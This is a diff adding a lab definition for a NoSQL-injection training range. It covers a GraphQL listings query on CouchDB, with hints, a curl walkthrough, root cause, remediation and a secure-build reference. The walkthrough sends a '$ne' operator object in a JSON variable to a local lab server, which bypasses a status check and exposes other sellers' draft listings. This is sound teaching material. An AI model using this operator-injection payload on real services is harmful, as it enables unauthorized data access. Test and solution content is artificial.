@@ -1,0 +1,99 @@
+# GQL-02: Draft listings. Lab data for the NoSQLi Range academy.
+id: GQL-02
+order: 41
+title: Draft listings
+category: graphql-api
+technique: operator
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql (introspection on; the mobile app uses /graphql/app)
+difficulty: Beginner
+engine: couchdb
+engine_version: CouchDB 3.5.3 (Mango)
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-1287
+summary: Query.listings takes its filter as a JSON variable and merges it into a CouchDB Mango selector. A status sent as text must
+  be "live", but a JSON variable can be an operator object.
+scenario: 'The Marketplace page shows Seller Hub sellers'' listings with listings(filter: $filter), sending {"category": "home"} in
+  the variables. Sellers keep their unpublished listings as drafts.'
+objective: Make the listings query return sellers' draft listings.
+application:
+  feature: 'Marketplace API: Query.listings (Seller Hub, CouchDB)'
+  route: POST /graphql
+  vulnerable_parameter: filter (JSON scalar, sent in variables)
+  other_parameters:
+  - first
+  query_context: 'Mango selector { type: "listing", status: "live", ...filter }; a text status other than live is refused'
+  start: /marketplace
+query:
+  vulnerable: 'POST /nm2_sellerhub_gql02/_find {"selector": {"type": "listing", "status": {"$ne": "live"}}, "limit": 50}'
+  secure: 'POST /nm2_sellerhub_gql02/_find {"selector": {"type": "listing", "category": {"$eq": "home"}, "status": "live"}, "limit":
+    50}'
+learning_objectives:
+- Send GraphQL variables of a JSON scalar type, objects included.
+- Use a Mango operator where a check only expects text.
+prerequisites:
+- CDB-01 helps.
+- curl, or any GraphQL client (GraphiQL, Insomnia, Postman).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: these queries need no account'
+completion:
+  rule: target_documents_returned
+  condition: The listings query returned sellers' draft listings.
+  evidence: The shop reports the ids of the listings it returned; the validator compares them with the draft listings.
+reset:
+  procedure: Deletes and recreates the partitioned CouchDB database nm2_sellerhub_gql02 (listings included) with a new member password,
+    and rebuilds nm2_lab_gql02. Your progress is kept.
+  scope:
+  - mongodb
+  - couchdb
+secure_implementation:
+  reference: services/shop/src/features/graphql.js (region NM2:GQL-02 secure, listings)
+  summary: 'filter takes category and seller as text compared with $eq; status: "live" is set last by the server.'
+code:
+  region: NM2:GQL-02
+  vulnerable: services/shop/src/vulnerable/gql02-listings.js
+  secure: services/shop/src/features/graphql.js
+source_to_sink:
+- 'Source: variables.filter of the listings query (JSON scalar).'
+- 'Check: a text status must be "live".'
+- 'Sink: POST /<db>/_find with { type, status: "live", ...filter }.'
+root_cause: The check assumes status is text, and the selector is built from the client's object, so an operator replaces the server's
+  status condition.
+remediation:
+- Build the selector on the server from typed values (input types instead of JSON).
+- Set the status condition last, with $eq.
+hints:
+- 'Watch the Marketplace page''s request: the filter travels in variables.'
+- '{"status": "draft"} is refused. Is a status that is not text refused too?'
+- Mango has $ne.
+solution:
+  walkthrough:
+  - text: 'Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser''s developer tools into a shell variable:'
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'The page''s own request:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "query($f: JSON) { listings(filter: $f, first: 50) { id seller title status } }", "variables": {"f": {"category": "home"}}}
+      JSON
+  - text: 'Asking for drafts as text is refused ("Only live listings are public."):'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "query($f: JSON) { listings(filter: $f, first: 50) { id seller title status } }", "variables": {"f": {"status": "draft"}}}
+      JSON
+  - text: 'Ask for every status that is not live:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "query($f: JSON) { listings(filter: $f, first: 50) { id seller title status } }", "variables": {"f": {"status": {"$ne": "live"}}}}
+      JSON
+  - text: Draft listings of many sellers come back and the lab is solved. In the secure build the request gets the error "filter takes
+      category and seller."
+database_notes: 'The spread replaces status: "live" with {"$ne": "live"}. A global _find on a partitioned database reads every seller''s
+  partition.'
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-02-vulnerable]
